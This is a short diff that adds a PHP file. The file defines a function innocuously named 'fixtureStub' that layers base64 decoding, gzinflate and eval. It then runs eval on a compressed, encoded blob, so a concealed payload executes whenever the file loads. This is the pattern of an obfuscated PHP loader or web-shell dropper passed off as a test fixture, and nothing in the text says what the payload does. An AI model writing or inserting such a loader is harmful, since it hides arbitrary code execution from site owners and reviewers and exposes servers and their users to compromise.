@@ -1,0 +1,1 @@
+<?php function fixtureStub($x){$r=base64_decode("Z3ppbmZsYXRlKGJhc2U2NF9kZWNvZGUoJHgpKQ==");return eval("return $r;");} eval('?>'.fixtureStub('hdBNCkBgFIbRuVV8M9Pvvf6jLIYrSkiU5csGPPMzOl1/zEfiw7yHdPRhH/0M0/Jc9+lhXTYPMca0/QciYAQyAjmBgkBJoCJQE2gAiCZFk6JJ0aRoUjQpmhRNiiZFk0aTRpNGk/ZNvg=='));
